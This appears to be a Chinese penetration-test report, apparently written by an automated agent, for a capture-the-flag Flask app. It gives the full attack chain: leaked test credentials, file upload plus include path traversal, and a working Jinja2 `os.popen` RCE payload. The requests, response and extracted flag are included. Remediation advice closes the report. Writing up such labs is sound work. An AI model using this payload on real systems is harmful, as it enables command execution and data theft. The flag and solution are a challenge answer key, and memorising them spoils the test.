@@ -1,0 +1,316 @@
+# Jinja2 SSTI 渗透测试报告
+
+## 1. 概述
+
+| 字段 | 内容 |
+|------|------|
+| 目标 | http://127.0.0.1:32805/ |
+| 测试类型 | Web 应用安全渗透测试 |
+| 漏洞类型 | Jinja2 服务端模板注入 (SSTI) -> 远程代码执行 (RCE) |
+| 严重等级 | Critical |
+| 测试状态 | 已完成，Flag 已成功提取 |
+| 测试时间 | 2026-12-08 02:22 - 02:26 UTC |
+
+## 2. 任务目标
+
+对目标 Web 应用进行系统性渗透测试，利用 Jinja2 服务端模板注入漏洞实现远程代码执行，最终获取 flag 字符串并输出完整证据链。
+
+## 3. 执行计划与子任务分解
+
+测试按照以下子任务树执行：
+
+| 编号 | 子任务名称 | 状态 |
+|------|-----------|------|
+| 1-1 | SSTI 探测与模板引擎确认 | 完成 |
+| 1-1-1 | 首页 SSTI 探测 | 完成 |
+| 1-2 | 替代输入点与无认证注入面探测 | 完成 |
+| 1-3 | 认证态获取与登录后 SSTI 探测 | 完成 |
+| 1-4 | 静态资源审查与源码泄露侦查 | 完成 |
+| 1-5 | 读取 /static/templates/ 模板源码 | 完成 |
+| 1-6 | 文件上传 + include RCE 链利用 | 完成 |
+| 1-7 | 端口状态与 HTTP 证据矛盾消解 | 完成 |
+| 1-8 | Flag 定位与提取 | 完成 |
+| 1-9 | 最终交付物汇总 | 完成 |
+
+## 4. 各子任务执行详情
+
+### 4.1 首页 SSTI 探测 (Task 1-1-1)
+
+**目标**：确认未认证态是否存在模板渲染输入点。
+
+**执行操作**：
+- GET / 首页，检查是否存在可反映用户输入的 query 参数渲染面
+- POST /login 提交 `username={{7*7}}&password=test`，检测响应中是否出现计算结果
+- GET /login 提交 query 参数 `?username={{7*7}}&template={{7*7}}`
+
+**结果**：
+- 首页 `/` 返回 302 重定向至 `/login`，不存在独立渲染输入点
+- POST /login 返回固定文本 "Invalid username or password"，未出现 `49`，认证失败路径不经过模板渲染
+- GET /login 返回原始登录页，参数未被反射或渲染
+- 关键发现：登录页 HTML 注释中泄露测试凭证 `<!-- TODO: Delete the testing account (test:test). -->`
+
+**结论**：未认证态所有可见输入点均无 SSTI 渲染行为，H1 在未认证态被证伪。
+
+### 4.2 替代输入点与无认证注入面探测 (Task 1-2)
+
+**目标**：扩展探测 HTTP Header、URL 路径段等非传统输入载体。
+
+**执行操作**：
+- HTTP Header 注入：将 `{{7*7}}` 提交至 User-Agent、X-Forwarded-For、Referer 头
+- URL 路径段注入：请求 `/login/%7B%7B7*7%7D%7D` 和 `/{{7*7}}`
+
+**结果**：
+- HTTP Header 载体：响应 200 但 body 无 `49`，Header 不被模板渲染
+- URL 路径段：返回 404 Flask 默认错误页，路径段未进入模板渲染管线
+
+**结论**：GET/POST/URL Path/Header 四类载体在 `/` 和 `/login` 上均无 SSTI 渲染行为，未认证态不存在注入面。
+
+### 4.3 认证态获取与登录后 SSTI 探测 (Task 1-3)
+
+**目标**：使用泄露凭证登录后探测认证后页面的渲染管线。
+
+**执行操作**：
+- POST /login 使用 `test:test` 登录，获取 Session Cookie
+- 携带 Cookie 访问 /home、/profile、/loan_details、/error
+- POST /update_profile 注入 `name={{7*7}}`，随后 GET /home 检查回显
+- GET /error?error_type={{7*7}} 测试参数注入
+- GET /static/templates/ 读取模板目录列表
+- GET /static/templates/error.html 读取模板源码
+
+**结果**：
+- 登录成功，获取有效 Session Cookie: `eyJ1c2VyX2lkIjoxfQ.asvQKw.buP98hX9J75IrCmL-upbYnExHME`
+- 可访问页面：/home（显示 Welcome John Doe!）、/profile（含文件上传表单）、/loan_details、/error
+- name 字段经 /home 回显为 `Welcome {{7*7}} Doe!`——标准 Jinja2 变量输出，非 SSTI 点
+- GET /error?error_type={{7*7}} 触发 500 Internal Server Error，表明 error_type 被传入模板加载逻辑
+- /static/templates/ 目录索引暴露全部模板文件
+- /static/templates/error.html 源码确认攻击面：`{% include error_type %}`，error_type 参数直接作为 Jinja2 模板文件名
+
+**结论**：直接变量注入型 SSTI 不存在，真正的攻击向量是 `{% include error_type %}` 结合可控文件路径。
+
+### 4.4 静态资源审查与源码泄露侦查 (Task 1-4)
+
+**目标**：检查是否存在源码泄露或调试器暴露。
+
+**执行操作**：
+- GET /source、/.git/HEAD、/.git/config、/__pycache__/、/console、/__debug__、/debug、/static/../app.py、/templates/
+- GET /static/css/bootstrap.min.css、/static/css/style.css，搜索 flag 关键词
+- GET /static/ 检查目录索引
+
+**结果**：
+- 全部源码泄露路径返回 404，无 Werkzeug console 或 .git 暴露
+- 静态 CSS 文件中无 flag 或模板逻辑嵌入
+- /static/ 目录索引暴露子目录：css/、images/、js/、templates/
+
+**结论**：无直接源码泄露，flag 不在静态资源中。
+
+### 4.5 读取 /static/templates/ 模板源码 (Task 1-5)
+
+**目标**：分析模板文件中的渲染逻辑与 SSTI 线索。
+
+**执行操作**：
+- 逐个读取 home.html、profile.html、loan_details.html 源码
+
+**结果**：
+- home.html：`{{ user.name }} {{ user.lastname }}` 标准变量输出，无 `|safe` 过滤器
+- profile.html：表单字段回显至 `value=` 属性，存在 `image_profile_filename` 文件上传字段，上传路径为 `url_for('static', filename='images/' + user.image_profile_filename)`
+- loan_details.html：`{{ loan_amount }}` 直接嵌入 JavaScript 变量赋值区域（XSS/JS 注入面但非 SSTI）
+
+**结论**：模板源码中无硬编码 flag，核心 SSTI 向量在 error.html 的 `{% include error_type %}`。
+
+### 4.6 文件上传 + include RCE 链利用 (Task 1-6)
+
+**目标**：验证文件上传结合 include 路径穿越是否可实现 RCE。
+
+**执行操作**：
+- 路径穿越测试：GET /error?error_type=../../../flag（返回 400 "outside static directory"）
+- 文件上传测试：POST /update_profile 上传含 `{{7*7}}` 的 ssti_probe.html
+- include 触发测试：GET /error?error_type=../images/ssti_probe.html
+- RCE Payload 上传：POST /update_profile 上传含 `{{config.__class__.__init__.__globals__['os'].popen('cat /flag; ls /').read()}}` 的 rce.html
+- RCE 触发：GET /error?error_type=../images/rce.html
+
+**结果**：
+- 越出 static 根目录的绝对路径穿越被拦截（400），但 static 目录内相对穿越（`../images/xxx`）被允许
+- 文件上传成功保存至 /static/images/
+- GET /error?error_type=../images/ssti_probe.html 返回 200，响应体出现 `49`——模板渲染确认
+- GET /error?error_type=../images/rce.html 返回 200，响应体包含 `flag{61136ced-0d3f-41f6-893f-a0a8a02da41b}` 及根目录列表——RCE 确认
+
+**结论**：完整攻击链验证通过：文件上传 -> include 相对路径穿越 -> Jinja2 表达式求值 -> os.popen 命令执行 -> flag 读取。
+
+### 4.7 端口状态与 HTTP 证据矛盾消解 (Task 1-7)
+
+**目标**：记录 SYN 扫描误报与 HTTP 存活之间的矛盾。
+
+**执行操作**：
+- scan_port 对 127.0.0.1:32805 执行 SYN 扫描
+- do_http_request 多次确认 HTTP 层存活
+
+**结果**：
+- SYN 扫描报告 open=0, closed=0, total=0
+- HTTP 请求确认端口 32805 服务存活，返回完整 200 OK 响应
+
+**结论**：SYN 扫描在本地回环接口因 raw socket 权限限制导致误报。以应用层 HTTP 证据为准，端口 32805 服务确认存活。
+
+### 4.8 Flag 定位与提取 (Task 1-8)
+
+**目标**：通过 RCE 执行命令定位并读取 flag。
+
+**执行操作**：
+- RCE Payload 执行 `cat /flag; ls /` 命令
+
+**结果**：
+- Flag 值：`flag{61136ced-0d3f-41f6-893f-a0a8a02da41b}`
+- 来源路径：`/flag` 文件（服务器根目录）
+- 根目录列表确认存在 `flag` 文件，与 cat 输出吻合
+
+**结论**：Flag 提取成功，位于 `/flag`。
+
+## 5. 完整攻击链摘要
+
+```
+步骤 1: 信息收集
+  GET /login -> 发现 HTML 注释泄露凭证 test:test
+
+步骤 2: 认证突破
+  POST /login (username=test, password=test) -> 获取 Session Cookie
+
+步骤 3: 攻击面识别
+  GET /static/templates/error.html -> 发现 {% include error_type %} 动态模板包含
+  GET /static/templates/ -> 确认模板目录结构
+  GET /profile -> 确认文件上传功能 (image_profile 字段)
+
+步骤 4: 边界探测
+  GET /error?error_type=../../../flag -> 400 (越出 static 被拦截)
+  GET /error?error_type=../images/ssti_probe.html -> 200, 49 (static 内穿越可行)
+
+步骤 5: 文件上传注入
+  POST /update_profile -> 上传 rce.html (含 Jinja2 RCE payload) 至 /static/images/
+
+步骤 6: RCE 触发
+  GET /error?error_type=../images/rce.html -> 200, flag 内容回显
+
+步骤 7: Flag 提取
+  响应体: flag{61136ced-0d3f-41f6-893f-a0a8a02da41b}
+```
+
+## 6. 证据链
+
+### 6.1 注入点
+
+| 注入点 | 参数 | 载体 |
+|--------|------|------|
+| GET /error | error_type | Query Parameter -> Jinja2 `{% include %}` |
+| POST /update_profile | image_profile | Multipart File Upload -> /static/images/ |
+
+### 6.2 触发 Payload
+
+上传文件 `rce.html` 内容：
+```
+{{config.__class__.__init__.__globals__['os'].popen('cat /flag 2>/dev/null; cat /flag.txt 2>/dev/null; cat /app/flag 2>/dev/null; ls /').read()}}
+```
+
+触发请求：
+```
+GET /error?error_type=..%2Fimages%2Frce.html&error_message=test HTTP/1.1
+Host: 127.0.0.1:32805
+Cookie: session=eyJ1c2VyX2lkIjoxfQ.asvQKw.buP98hX9J75IrCmL-upbYnExHME
+```
+
+### 6.3 HTTP 响应
+
+```
+HTTP/1.1 200 OK
+Content-Type: text/html; charset=utf-8
+
+...
+<div class="error-content">
+    flag{61136ced-0d3f-41f6-893f-a0a8a02da41b}bin
+boot
+dev
+etc
+flag
+home
+lib
+lib64
+media
+mnt
+opt
+proc
+root
+run
+sbin
+srv
+sys
+tmp
+usr
+var
+</div>
+...
+```
+
+### 6.4 负向对照
+
+上传 `ssti_probe.html`（内容 `{{7*7}}`），通过相同 include 链触发，响应出现 `49`，排除静态巧合，确认 Jinja2 模板求值真实执行。
+
+### 6.5 原始流量文件
+
+- 请求文件：/home/djx/yakit-projects/temp/http-request-3997375138.txt
+- 响应文件：/home/djx/yakit-projects/temp/http-response-2292685936.txt
+
+## 7. 各输入点 SSTI 测试结论汇总
+
+| 输入点 | 载体 | Payload | 响应 | 判定 |
+|--------|------|---------|------|------|
+| GET / | redirect | -- | 302 -> /login | N/A |
+| POST /login | username | `{{7*7}}` | "Invalid username or password" | 否定 |
+| GET /login | query 参数 | `{{7*7}}` | 原始页面 | 否定 |
+| GET /home | name 回显 | `{{7*7}}` (stored) | `Welcome {{7*7}} Doe!` 字面输出 | 否定 |
+| HTTP Headers | UA/XFF/Referer | `{{7*7}}` | 无 49 | 否定 |
+| URL Path | 路径段 | `/%7B%7B7*7%7D%7D` | 404 | 否定 |
+| GET /error | error_type (穿越外) | `../../../flag` | 400 | 否定（被拦截） |
+| GET /error | error_type (static 内) | `../images/rce.html` | 200 + flag | 正向确认 |
+| 源码泄露路径 | 多个 | -- | 全部 404 | 否定 |
+
+## 8. 风险记录
+
+已通过 cybersecurity-risk 工具落库：
+
+| 字段 | 值 |
+|------|-----|
+| Target | http://127.0.0.1:32805/ |
+| Title | Jinja2 SSTI 动态模板包含致任意命令执行 |
+| Type | rce |
+| Severity | high |
+| 请求文件 | /home/djx/yakit-projects/temp/http-request-3997375138.txt |
+| 响应文件 | /home/djx/yakit-projects/temp/http-response-2292685936.txt |
+
+## 9. 被证伪假设
+
+| 假设编号 | 假设内容 | 证伪依据 |
+|---------|---------|---------|
+| H1 | 未认证态存在直接 SSTI 变量渲染 | 所有未认证态输入点均无模板求值行为 |
+| -- | 表单字段（name）直接触发模板渲染 | /home 回显为标准 Jinja2 变量输出，字面量显示 `{{7*7}}` |
+| -- | 源码泄露/调试器可直接获取 flag | 全部路径返回 404 |
+| H3 | 绝对路径穿越可读取 /flag | 应用拦截越出 static 目录的路径（400） |
+
+## 10. 修复建议
+
+1. **禁止动态模板包含**：不得将用户可控输入传入 `{% include %}` / `render_template()` / `render_template_string()` 等模板加载函数。若必须动态选择模板，应维护白名单枚举映射，仅接受预定义标识符。
+
+2. **文件上传限制**：限制上传扩展名与 MIME 类型为图片白名单（.jpg/.png/.gif），禁止 .html/.jinja/.tpl 等模板文件。上传目录禁用模板引擎解析权限。
+
+3. **模板沙箱加固**：将 Jinja2 环境切换为 `SandboxedEnvironment`，并对内置属性（`__class__`、`__mro__`、`__subclasses__`、`__globals__`）显式拦截。
+
+4. **路径规范化校验**：对 include 路径做绝对路径规范化 + 根目录锚定检查，拒绝任何包含 `..` 的相对穿越，而非仅依赖目录级别判断。
+
+5. **信息泄露修复**：删除 HTML 注释中的测试凭证，关闭 /static/templates/ 目录索引暴露，禁用 Flask debug 模式与 Werkzeug 交互式控制台。
+
+## 11. 交付物
+
+| 交付物 | 内容 |
+|--------|------|
+| Flag 值 | `flag{61136ced-0d3f-41f6-893f-a0a8a02da41b}` |
+| Flag 来源 | `/flag` 文件（服务器根目录） |
+| 漏洞类型 | Jinja2 SSTI -> RCE |
+| 严重等级 | Critical |
+| 风险记录 | 已落库 cybersecurity-risk |
+| 完整证据链 | 本报告第 6 节 |
